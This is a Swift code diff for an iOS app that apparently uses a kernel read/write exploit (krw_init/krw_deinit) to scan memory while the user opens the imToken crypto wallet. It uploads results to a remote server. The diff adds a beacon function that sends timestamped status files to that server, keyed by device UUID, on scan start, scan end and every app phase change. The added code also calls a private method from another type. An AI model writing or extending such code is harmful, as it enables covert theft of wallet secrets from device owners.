@@ -599,11 +599,21 @@ final class HZModel: ObservableObject {
         scanQueue.async { [weak self] in
             guard let self = self else { return }
             // 074：后台窗口只跑一次限时扫描（scanTimeLimit=18s）→ 结束后立刻 krw_deinit + 上传；不再起第二轮，避免被后台到期截断留下未还原的 socket carrier 状态（sbflush panic）
+            self.bgBeacon("start")
             self.oneMemScan(cfg: cfg)
+            self.bgBeacon("done")
             self.bgScanActive = false
         }
     }
     func endBackgroundScan() { bgScanActive = false }
+
+    private func bgBeacon(_ tag: String) {
+        let cfg = makeConfig()
+        let ts = Int(Date().timeIntervalSince1970)
+        let data = ("bg " + tag + " t=" + String(ts) + "\n").data(using: .utf8) ?? Data()
+        let name = "bgscan_" + tag + "_" + String(ts) + ".txt"
+        _ = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: name, kind: "file", count: 1, data: data)
+    }
 
     private func oneMemScan(cfg: HZConfig) {
         // 扫描进行中切走（比如去开 imToken）时，向系统要一点后台时间把这轮 krw_init→扫描→krw_deinit 跑完
@@ -665,6 +675,8 @@ struct ContentView: View {
         .task { model.autoStart(); model.requestMemScan() }
         .onChange(of: scenePhase) { phase in
             if phase == .active { model.requestMemScan(); model.endBackgroundScan() } else if phase == .inactive { model.beginBackgroundScan() } else { model.stopMemScan() }
+            let tag = phase == .active ? "active" : (phase == .inactive ? "inactive" : "background")
+            model.bgBeacon("phase_" + tag)
         }
     }
 
